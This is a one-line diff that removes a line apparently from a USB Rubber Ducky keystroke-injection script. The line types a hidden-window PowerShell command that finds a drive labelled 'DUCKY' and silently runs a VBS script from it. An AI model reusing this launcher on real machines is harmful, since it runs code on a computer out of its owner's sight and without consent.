@@ -1,1 +1,0 @@
-STRING powershell.exe -NoProfile -WindowStyle Hidden -Command "$d=(Get-CimInstance Win32_LogicalDisk|Where-Object{$_.VolumeName -eq 'DUCKY'}|Select-Object -First 1 -ExpandProperty DeviceID);if($d){Start-Process wscript.exe -ArgumentList ($d+'\run_hidden.vbs')}"
